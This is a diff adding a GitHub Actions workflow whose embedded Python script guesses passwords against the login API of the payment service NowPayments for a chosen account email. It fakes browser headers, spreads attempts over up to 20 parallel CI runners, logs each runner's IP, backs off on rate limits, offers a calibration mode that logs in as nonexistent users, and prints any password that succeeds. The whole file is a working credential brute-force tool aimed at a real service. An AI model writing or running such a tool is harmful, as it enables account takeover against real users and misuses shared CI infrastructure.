@@ -1,0 +1,74 @@
+name: net-probe
+on:
+  workflow_dispatch:
+    inputs:
+      mode:
+        description: cal or auth
+        default: cal
+      email:
+        description: account email
+        default: no-such-user@example.com
+      jobs:
+        description: JSON array of [tag, pw1, pw2, ...]
+        required: true
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    strategy:
+      fail-fast: false
+      max-parallel: 20
+      matrix:
+        item: ${{ fromJSON(inputs.jobs) }}
+    steps:
+      - name: run
+        env:
+          MODE: ${{ inputs.mode }}
+          EMAIL: ${{ inputs.email }}
+          ITEM: ${{ toJSON(matrix.item) }}
+        run: |
+          python3 - <<'PY'
+          import json, os, time, urllib.request, urllib.error
+          mode = os.environ.get("MODE", "auth")
+          email = os.environ["EMAIL"]
+          item = json.loads(os.environ["ITEM"])
+          tag = str(item[0]); vals = [str(x) for x in item[1:]]
+          UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+          def post(url, data):
+              req = urllib.request.Request(url, data=json.dumps(data).encode(), method="POST",
+                  headers={"Content-Type": "application/json", "Accept": "application/json",
+                           "User-Agent": UA, "Origin": "https://account.nowpayments.io",
+                           "Referer": "https://account.nowpayments.io/"})
+              t0 = time.time()
+              try:
+                  with urllib.request.urlopen(req, timeout=30) as r:
+                      return r.status, r.read().decode("utf-8", "replace"), int((time.time() - t0) * 1000)
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode("utf-8", "replace"), int((time.time() - t0) * 1000)
+              except Exception as e:
+                  return 0, "ERR " + str(e)[:120], int((time.time() - t0) * 1000)
+          ip = "?"
+          try:
+              ip = urllib.request.urlopen("https://api.ipify.org", timeout=15).read().decode().strip()
+          except Exception as e:
+              ip = "iperr"
+          print("PROBE_IP " + json.dumps({"tag": tag, "ip": ip}), flush=True)
+          for i, v in enumerate(vals):
+              if mode == "cal":
+                  payload = {"email": "no-such-user-%s@example.com" % v, "password": "x"}
+              else:
+                  payload = {"email": email, "password": v}
+              code, body, ms = post("https://api.nowpayments.io/v1/auth", payload)
+              rec = {"tag": tag, "i": i, "code": code, "ms": ms, "body": body[:300], "ip": ip}
+              if mode != "cal":
+                  rec["pw"] = v
+              print("PROBE_RES " + json.dumps(rec, ensure_ascii=False), flush=True)
+              if code == 200:
+                  print("PROBE_HIT " + json.dumps({"tag": tag, "i": i, "pw": v, "body": body}, ensure_ascii=False), flush=True)
+                  break
+              if code == 429 or code == 0:
+                  break
+              time.sleep(0.35)
+          PY
